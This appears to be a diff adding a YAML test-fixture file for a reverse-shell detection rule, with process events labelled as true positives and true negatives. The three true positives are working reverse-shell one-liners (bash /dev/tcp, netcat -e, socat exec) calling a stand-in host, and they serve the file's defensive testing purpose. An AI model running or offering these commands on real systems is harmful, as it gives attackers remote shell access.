@@ -1,0 +1,22 @@
+true_positives:
+  - description: Bash /dev/tcp reverse shell
+    event:
+      Image: '/usr/bin/bash'
+      CommandLine: 'bash -i >& /dev/tcp/198.51.100.7/4444 0>&1'
+  - description: Netcat with -e
+    event:
+      Image: '/usr/bin/nc'
+      CommandLine: 'nc 198.51.100.7 4444 -e /bin/sh'
+  - description: Socat exec
+    event:
+      Image: '/usr/bin/socat'
+      CommandLine: 'socat exec:"bash -li",pty,stderr tcp:198.51.100.7:4444'
+true_negatives:
+  - description: Netcat port check
+    event:
+      Image: '/usr/bin/nc'
+      CommandLine: 'nc -zv db01 5432'
+  - description: Normal bash script
+    event:
+      Image: '/usr/bin/bash'
+      CommandLine: 'bash /opt/backup/run.sh'
